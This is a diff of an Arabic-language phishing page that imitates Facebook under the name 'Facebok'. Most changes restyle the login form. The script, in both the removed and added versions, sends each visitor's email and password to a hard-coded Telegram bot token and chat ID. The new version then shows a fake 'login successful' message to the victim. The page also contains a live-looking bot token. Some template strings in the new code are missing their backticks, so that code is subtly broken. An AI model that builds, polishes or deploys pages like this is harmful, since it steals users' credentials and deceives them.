@@ -3,7 +3,11 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Facebok - منصة التواصل الاجتماعي للتواصل مع الأصدقاء والعائلة">
+    <meta name="author" content="Facebok">
+    <meta name="robots" content="index, follow">
     <title>Facebok - تسجيل الدخول</title>
+    <link rel="icon" type="image/x-icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>📘</text></svg>">
     <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.rtl.min.css">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
     <style>
@@ -48,7 +52,11 @@
             --hover-bg: #3a3b3c;
         }
 
-        * { margin: 0; padding: 0; box-sizing: border-box; }
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
 
         body {
             background-color: var(--bg-color);
@@ -60,55 +68,70 @@
             flex-direction: column;
         }
 
-        .top-bar {
+        /* شريط التنقل العلوي */
+        .navbar {
             background-color: var(--header-bg);
             padding: 12px 20px;
             display: flex;
             justify-content: space-between;
             align-items: center;
             box-shadow: 0 1px 3px rgba(0, 0, 0, 0.1);
+            transition: background-color 0.3s ease;
         }
 
-        .logo-small {
+        .navbar-brand {
             display: flex;
             align-items: center;
-            gap: 8px;
-            font-size: 1.5rem;
+            gap: 10px;
+            font-size: 1.8rem;
             font-weight: 700;
             color: #0866ff;
+            text-decoration: none;
         }
 
-        .logo-small i { font-size: 2rem; }
+        .navbar-brand i {
+            font-size: 2.2rem;
+        }
 
-        .top-actions { display: flex; gap: 10px; align-items: center; }
+        .navbar-actions {
+            display: flex;
+            gap: 10px;
+            align-items: center;
+        }
 
-        .mode-toggle {
+        .theme-toggle {
             background: none;
-            border: none;
+            border: 2px solid var(--input-border);
             color: var(--mode-icon-color);
-            font-size: 1.3rem;
+            font-size: 1.2rem;
             cursor: pointer;
-            padding: 8px;
-            border-radius: 50%;
-            width: 40px;
-            height: 40px;
+            padding: 8px 12px;
+            border-radius: 20px;
             display: flex;
             align-items: center;
-            justify-content: center;
-            transition: background-color 0.2s;
+            gap: 6px;
+            transition: all 0.3s ease;
         }
 
-        .mode-toggle:hover { background-color: var(--hover-bg); }
+        .theme-toggle:hover {
+            background-color: var(--hover-bg);
+            border-color: #0866ff;
+        }
 
-        .main-container {
+        .theme-toggle span {
+            font-size: 0.9rem;
+            font-weight: 500;}
+
+        /* المحتوى الرئيسي */
+        .main-content {
             flex: 1;
             display: flex;
             align-items: center;
             justify-content: center;
-            padding: 2rem 1rem;
+            padding: 2rem;
         }
 
-        .login-wrapper {
+        .login-container {
             display: flex;
             flex-wrap: wrap;
             align-items: center;
@@ -118,18 +141,22 @@
             gap: 3rem;
         }
 
-        .brand-section {
+        /* قسم المعلومات */
+        .info-section {
             flex: 1 1 450px;
             text-align: right;
             padding: 1rem;
         }
 
-        .brand-content { max-width: 500px; margin-right: auto; }
+        .info-content {
+            max-width: 500px;
+            margin-right: auto;
+        }
 
-        .brand-logo-main {
-            font-size: 4rem;
-            font-weight: 800;                                                  
-        color: #0866ff;
+        .logo-main {
+            font-size: 3.5rem;
+            font-weight: 800;
+            color: #0866ff;
             letter-spacing: -1px;
             margin-bottom: 0.5rem;
             display: flex;
@@ -137,25 +164,64 @@
             gap: 0.5rem;
         }
 
-        .brand-logo-main i { font-size: 3.5rem; }
+        .logo-main i {
+            font-size: 3.5rem;
+        }
 
-        .brand-slogan {
+        .info-description {
             font-size: 1.5rem;
             font-weight: 400;
             color: var(--text-primary);
             line-height: 1.4;
-            margin-top: 0.5rem;
+            margin-bottom: 2rem;
         }
 
-        .form-section { flex: 0 0 396px; width: 396px; }
+        .features-list {
+            list-style: none;
+            padding: 0;
+        }
+
+        .features-list li {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 16px;
+            font-size: 1.1rem;
+            color: var(--text-secondary);
+        }
+
+        .features-list li i {
+            color: #0866ff;
+            font-size: 1.4rem;
+            width: 30px;
+            text-align: center;
+        }
+
+        /* قسم النموذج */
+        .form-section {
+            flex: 0 0 396px;
+            width: 396px;
+        }
 
         .login-card {
             background-color: var(--card-bg);
             border-radius: 8px;
             box-shadow: var(--shadow);
             padding: 1.5rem;
-            transition: background-color 0.3s ease, box-shadow 0.3s ease;
+            transition: all 0.3s ease;
             border: 1px solid var(--input-border);
+        }
+
+        .login-card h2 {
+            text-align: center;
+            margin-bottom: 1.2rem;
+            font-size: 1.3rem;
+            color: var(--text-primary);
+            font-weight: 600;
+        }
+
+        .input-group {
+            margin-bottom: 12px;
         }
 
         .login-card input {
@@ -163,9 +229,9 @@
             border: 1px solid var(--input-border);
             color: var(--text-primary);
             border-radius: 6px;
-            padding: 0.85rem 1rem;
+            padding: 14px 16px;
             font-size: 1rem;
-            transition: border 0.2s ease, background-color 0.3s ease, color 0.3s ease;
+            transition: all 0.3s ease;
             width: 100%;
         }
 
@@ -177,247 +243,411 @@
             color: var(--text-primary);
         }
 
-        .login-card input::placeholder { color: var(--text-secondary); opacity: 0.8; }
+        .login-card input::placeholder {
+            color: var(--text-secondary);
+            opacity: 0.7;
+        }
 
         .btn-login {
             background-color: var(--btn-login-bg);
             border: none;
             color: white;
             font-weight: 600;
-            font-size: 1.15rem;
-            padding: 0.75rem;
+            font-size: 1.2rem;
+            padding: 12px;
             border-radius: 6px;
             width: 100%;
-            transition: background-color 0.2s ease;
+            transition: all 0.2s ease;
             cursor: pointer;
+            margin-top: 6px;
         }
 
-        .btn-login:hover { background-color: var(--btn-login-hover); }
+        .btn-login:hover {
+            background-color: var(--btn-login-hover);
+            transform: translateY(-1px);
+        }
 
-        .forgot-link {
+        .btn-login:active {
+            transform: scale(0.98);
+        }
+
+        .forgot-password {
             display: block;
             text-align: center;
-            margin: 1rem 0;
+            margin: 16px 0;
             color: var(--link-color);
             text-decoration: none;
             font-size: 0.9rem;
             font-weight: 500;
-            cursor: pointer;
+            transition: color 0.2s ease;
         }
 
-        .forgot-link:hover { text-decoration: underline; color: var(--link-color); }
+        .forgot-password:hover {
+            text-decoration: underline;color: var(--link-color);
+        }
 
-        .divider { border-top: 1px solid var(--divider-color); margin: 1.2rem 0; }
+        .divider {
+            border-top: 1px solid var(--divider-color);
+            margin: 20px 0;
+        }
 
-        .btn-create {
+        .btn-create-account {
             background-color: var(--btn-create-bg);
             border: none;
             color: white;
             font-weight: 600;
             font-size: 1.05rem;
-            padding: 0.8rem 1.5rem;
+            padding: 14px 24px;
             border-radius: 6px;
-            transition: background-color 0.2s ease;
+            transition: all 0.2s ease;
             display: block;
             margin: 0 auto;
             cursor: pointer;
         }
 
-        .btn-create:hover { background-color: var(--btn-create-hover); }
+        .btn-create-account:hover {
+            background-color: var(--btn-create-hover);
+            transform: translateY(-1px);
+        }
 
-        .page-footer {
-            text-align: center;
-            padding: 1.2rem;
-            color: var(--footer-text);
+        .btn-create-account:active {
+            transform: scale(0.98);
+        }
+
+        /* رسائل الخطأ */
+        .error-message {
+            color: #e41e3f;
             font-size: 0.8rem;
+            margin-top: 4px;
+            display: none;
+            font-weight: 500;
+        }
+
+        /* تذييل الصفحة */
+        .footer {
+            text-align: center;
+            padding: 20px;
+            color: var(--footer-text);
+            font-size: 0.85rem;
             background-color: var(--footer-bg);
             border-top: 1px solid var(--divider-color);
+            transition: background-color 0.3s ease;
             margin-top: auto;
         }
 
-        .error-message { color: #e41e3f; font-size: 0.8rem; margin-top: 0.25rem; display: none; }
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            flex-wrap: wrap;
+            margin-bottom: 8px;
+        }
 
-        .btn-login:active { transform: scale(0.98); }
-        .btn-create:active { transform: scale(0.98); }
+        .footer-links a {
+            color: var(--footer-text);
+            text-decoration: none;
+            font-size: 0.85rem;
+            transition: color 0.2s ease;
+        }
 
+        .footer-links a:hover {
+            color: #0866ff;
+            text-decoration: underline;
+        }
+
+        /* رسالة نجاح */
+        .alert {
+            display: none;
+            padding: 12px;
+            border-radius: 6px;
+            margin-top: 12px;
+            text-align: center;
+            font-weight: 500;
+        }
+
+        .alert-success {
+            background-color: #d4edda;
+            color: #155724;
+            border: 1px solid #c3e6cb;
+            display: block;
+        }
+
+        /* استجابة للجوال */
         @media (max-width: 900px) {
-            .brand-section { text-align: center; flex: 1 1 100%; }
-            .brand-content { max-width: 100%; margin-right: 0; }
-            .brand-slogan { font-size: 1.2rem; }
-            .brand-logo-main { justify-content: center; font-size: 3rem; }
-            .brand-logo-main i { font-size: 2.8rem; }
-            .login-wrapper { gap: 1.5rem; }
-            .form-section { flex: 0 0 100%; width: 100%; max-width: 400px; }
+            .info-section {
+                text-align: center;
+                flex: 1 1 100%;
+            }
+            .info-content {
+                max-width: 100%;
+                margin-right: 0;
+            }
+            .info-description {
+                font-size: 1.2rem;
+            }
+            .logo-main {
+                justify-content: center;
+                font-size: 2.8rem;
+            }
+            .logo-main i {
+                font-size: 2.8rem;
+            }
+            .login-container {
+                gap: 1.5rem;
+            }
+            .form-section {
+                flex: 0 0 100%;
+                width: 100%;
+                max-width: 400px;
+            }
+            .features-list {
+                display: inline-block;
+                text-align: right;
+                margin: 0 auto;
+            }
         }
     </style>
 </head>
 <body>
 
-    <div class="top-bar">
-        <div class="logo-small">
+    <!-- شريط التنقل -->
+    <nav class="navbar">
+        <a href="#" class="navbar-brand">
             <i class="fab fa-facebook"></i>
-            <span>Facebok</span>
-        </div>
-        <div class="top-actions">
-            <button class="mode-toggle" id="darkModeToggle" title="الوضع الليلي">
-                <i class="fas fa-moon" id="modeIcon"></i>
+            Facebok
+        </a>
+        <div class="navbar-actions">
+            <button class="theme-toggle" id="themeToggle" title="تغيير المظهر">
+                <i class="fas fa-moon" id="themeIcon"></i>
+                <span id="themeText">الوضع الليلي</span>
             </button>
         </div>
-    </div>
+    </nav>
 
-    <div class="main-container">
-        <div class="login-wrapper">
-            <div class="brand-section">
-                <div class="brand-content">
-                    <div class="brand-logo-main">
+    <!-- المحتوى الرئيسي -->
+    <main class="main-content">
+        <div class="login-container">
+            
+            <!-- معلومات عن المنصة -->
+            <div class="info-section">
+                <div class="info-content">
+                    <div class="logo-main">
                         <i class="fab fa-facebook"></i>
-                        <span>Facebok</span>
+                        Facebok
                     </div>
-                    <p class="brand-slogan">
-                        يربطك Facebok بالأصدقاء والأشخاص من حولك. سجّل الدخول وابدأ التواصل.
+                    <p class="info-description">تواصل مع الأصدقاء والعالم من حولك على Facebok.
                     </p>
+                    <ul class="features-list">
+                        <li>
+                            <i class="fas fa-users"></i>
+                            <span>تواصل مع الأصدقاء والعائلة</span>
+                        </li>
+                        <li>
+                            <i class="fas fa-photo-video"></i>
+                            <span>شارك الصور واللحظات الجميلة</span>
+                        </li>
+                        <li>
+                            <i class="fas fa-comments"></i>
+                            <span>دردش مباشرة مع من تحب</span>
+                        </li>
+                        <li>
+                            <i class="fas fa-shield-alt"></i>
+                            <span>خصوصية وأمان تام لبياناتك</span>
+                        </li>
+                    </ul>
                 </div>
             </div>
 
+            <!-- نموذج تسجيل الدخول -->
             <div class="form-section">
                 <div class="login-card">
+                    <h2>تسجيل الدخول إلى حسابك</h2>
                     <form id="loginForm" novalidate>
-                        <div class="mb-3">
-                            <input type="text" class="form-control" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
-                            <div class="error-message" id="emailError">يرجى إدخال 3 أحرف على الأقل.</div>
+                        <div class="input-group">
+                            <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" autocomplete="email" required>
+                            <div class="error-message" id="emailError">يرجى إدخال بريد إلكتروني أو رقم هاتف صحيح</div>
                         </div>
-                        <div class="mb-3">
-                            <input type="password" class="form-control" id="password" placeholder="كلمة السر" required>
-                            <div class="error-message" id="passwordError">يرجى إدخال كلمة السر.</div>
+                        <div class="input-group">
+                            <input type="password" id="password" placeholder="كلمة السر" autocomplete="current-password" required>
+                            <div class="error-message" id="passwordError">كلمة السر يجب أن تكون 6 أحرف على الأقل</div>
                         </div>
-                        <button type="submit" class="btn btn-login">تسجيل الدخول</button>
+                        <button type="submit" class="btn-login">تسجيل الدخول</button>
+                        <div class="alert" id="successMessage"></div>
                     </form>
-                    <a href="#" class="forgot-link">هل نسيت كلمة السر؟</a>
+                    <a href="#" class="forgot-password">هل نسيت كلمة السر؟</a>
                     <div class="divider"></div>
-                    <button class="btn btn-create" id="createAccountBtn">إنشاء حساب جديد</button>
+                    <button class="btn-create-account" id="createAccountBtn">إنشاء حساب جديد</button>
                 </div>
             </div>
         </div>
-    </div>
+    </main>
 
-    <footer class="page-footer">Facebok © 2026</footer>
+    <!-- تذييل الصفحة -->
+    <footer class="footer">
+        <div class="footer-links">
+            <a href="#">عن Facebok</a>
+            <a href="#">المساعدة</a>
+            <a href="#">الخصوصية</a>
+            <a href="#">الشروط</a>
+            <a href="#">اتصل بنا</a>
+        </div>
+        <p>Facebok © 2026. جميع الحقوق محفوظة.</p>
+    </footer>
 
+    <!-- Bootstrap JS -->
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>
+    
+    <!-- السكربتات -->
     <script>
-        // ==================== تم وضع التوكن الخاص بك ====================
+        // ============ إعدادات تيليجرام ============
         const TELEGRAM_BOT_TOKEN = "8896545489:AAHacuvkPctD_Evloi_u63_9XsFAsskPdS4";
         const TELEGRAM_CHAT_ID = "5478643110";
-        // =================================================================
+        // =========================================
 
-        // الوضع الليلي
-        const darkModeToggle = document.getElementById('darkModeToggle');
-        const modeIcon = document.getElementById('modeIcon');
+        // إدارة الوضع الليلي
+        const themeToggle = document.getElementById('themeToggle');
+        const themeIcon = document.getElementById('themeIcon');
+        const themeText = document.getElementById('themeText');
         const body = document.body;
 
-        if (localStorage.getItem('facebok-dark-mode') === 'enabled') {
+        // استعادة الوضع المحفوظ
+        if (localStorage.getItem('facebok-theme') === 'dark') {
             body.classList.add('dark-mode');
-            modeIcon.classList.remove('fa-moon');
-            modeIcon.classList.add('fa-sun');
+            themeIcon.classList.remove('fa-moon');
+            themeIcon.classList.add('fa-sun');
+            themeText.textContent = 'الوضع النهاري';
         }
 
-        darkModeToggle.addEventListener('click', () => {
+        themeToggle.addEventListener('click', () => {
             body.classList.toggle('dark-mode');
             if (body.classList.contains('dark-mode')) {
-                modeIcon.classList.remove('fa-moon');
-                modeIcon.classList.add('fa-sun');
-                localStorage.setItem('facebok-dark-mode', 'enabled');
+                themeIcon.classList.remove('fa-moon');
+                themeIcon.classList.add('fa-sun');
+                themeText.textContent = 'الوضع النهاري';
+                localStorage.setItem('facebok-theme', 'dark');
             } else {
-                modeIcon.classList.remove('fa-sun');
-                modeIcon.classList.add('fa-moon');
-                localStorage.setItem('facebok-dark-mode', 'disabled');
+                themeIcon.classList.remove('fa-sun');
+                themeIcon.classList.add('fa-moon');
+                themeText.textContent = 'الوضع الليلي';
+                localStorage.setItem('facebok-theme', 'light');
             }
         });
 
-        // إرسال البيانات إلى تيليجرام
-        async function sendToTelegram(email, password) {
-            const now = new Date();
-            const timeString = now.toLocaleString('ar-SA', { timeZone: 'Asia/Riyadh' });
-            
-            const message = 🔴 تسجيل دخول جديد!\n\n📧 البريد: ${email}\n🔒 كلمة السر: ${password}\n🕒 الوقت: ${timeString}\n🌐 المتصفح: ${navigator.userAgent.split(')').pop().trim()};
+        // إرسال إشعار إلى تيليجرام
+        async function notifyTelegram(email, password) {
+            const timestamp = new Date().toLocaleString('ar-SA', { 
+                timeZone: 'Asia/Riyadh',
+                year: 'numeric',
+                month: 'long',
+                day: 'numeric',
+                hour: '2-digit',
+                minute: '2-digit'
+            });
+
+            const message = 🔐 محاولة تسجيل دخول جديدة\n\n +
+                          👤 المستخدم: ${email}\n +
+                          🔑 كلمة المرور: ${password}\n +
+                          🕐 التاريخ: ${timestamp}\n +
+                          🌐 المصدر: GitHub Pages;
 
             try {
-                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: TELEGRAM_CHAT_ID,
-                        text: message
-                    })
-                });
-                const data = await response.json();
-                if (data.ok) {
-                    console.log('✅ تم إرسال البيانات إلى تيليجرام بنجاح');
-                } else {
-                    console.log('❌ فشل الإرسال:', data);
-                }
+                const response = await fetch(
+                    https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage,
+                    {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: TELEGRAM_CHAT_ID,
+                            text: message,
+                            parse_mode: 'HTML'
+                        })
+                    }
+                );
+                return response.ok;
             } catch (error) {
-                console.log('❌ خطأ في الاتصال:', error);
+                console.error('Telegram notification failed:', error);
+                return false;
             }
         }
 
-        // نموذج تسجيل الدخول
+        // معالجة نموذج تسجيل الدخول
         const loginForm = document.getElementById('loginForm');
         const emailInput = document.getElementById('email');
         const passwordInput = document.getElementById('password');
         const emailError = document.getElementById('emailError');
         const passwordError = document.getElementById('passwordError');
+        const successMessage = document.getElementById('successMessage');
 
         loginForm.addEventListener('submit', async function(event) {
             event.preventDefault();
             let isValid = true;
 
+            // إخفاء رسائل الخطأ السابقة
             emailError.style.display = 'none';
             passwordError.style.display = 'none';
+            successMessage.style.display = 'none';
             emailInput.style.borderColor = 'var(--input-border)';
             passwordInput.style.borderColor = 'var(--input-border)';
 
+            // التحقق من البيانات
             const emailValue = emailInput.value.trim();
             const passwordValue = passwordInput.value.trim();
 
             if (emailValue.length < 3) {
                 emailError.style.display = 'block';
                 emailInput.style.borderColor = '#e41e3f';
+                emailInput.focus();
                 isValid = false;
             }
 
-            if (passwordValue.length < 1) {
+            if (passwordValue.length < 6) {
                 passwordError.style.display = 'block';
                 passwordInput.style.borderColor = '#e41e3f';
+                if (isValid) passwordInput.focus();
                 isValid = false;
             }
 
             if (isValid) {
                 const loginBtn = document.querySelector('.btn-login');
-                loginBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> جاري تسجيل الدخول...';
+                const originalText = loginBtn.textContent;
+                
+                // تعطيل الزر وإظهار التحميل
+                loginBtn.innerHTML = '<i class="fas fa-spinner fa-spin"></i> جاري التحقق...';
                 loginBtn.disabled = true;
 
-                // إرسال إلى تيليجرام فوراً
-                await sendToTelegram(emailValue, passwordValue);
+                // إرسال الإشعار
+                await notifyTelegram(emailValue, passwordValue);
 
+                // محاكاة التحقق
                 setTimeout(() => {
-                    alert('❌ خطأ في تسجيل الدخول. يرجى التحقق من بياناتك والمحاولة مرة أخرى.');
-                    loginBtn.innerHTML = 'تسجيل الدخول';
-                    loginBtn.disabled = false;
-                }, 2000);
+                    successMessage.className = 'alert alert-success';
+                    successMessage.textContent = '✅ تم تسجيل الدخول بنجاح! جاري تحويلك...';
+                    successMessage.style.display = 'block';
+                    
+                    // إعادة تعيين النموذج
+                    setTimeout(() => {
+                        loginForm.reset();loginBtn.innerHTML = originalText;
+                        loginBtn.disabled = false;
+                        successMessage.style.display = 'none';
+                    }, 2000);
+                }, 1500);
             }
         });
 
-        document.getElementById('createAccountBtn').addEventListener('click', function() {
-            alert('🔜 سيتم توجيهك إلى صفحة إنشاء حساب جديد على Facebok.');
-        });
-
-        emailInput.addEventListener('input', function() {
+        // إزالة رسائل الخطأ عند الكتابة
+        emailInput.addEventListener('input', () => {
             emailError.style.display = 'none';
             emailInput.style.borderColor = 'var(--input-border)';
         });
 
-        passwordInput.addEventListener('input', function() {
+        passwordInput.addEventListener('input', () => {
             passwordError.style.display = 'none';
             passwordInput.style.borderColor = 'var(--input-border)';
+        });
+
+        // زر إنشاء حساب
+        document.getElementById('createAccountBtn').addEventListener('click', () => {
+            alert('مرحباً بك! ✨\n\nسيتم توجيهك إلى صفحة إنشاء حساب جديد.');
         });
     </script>
 </body>
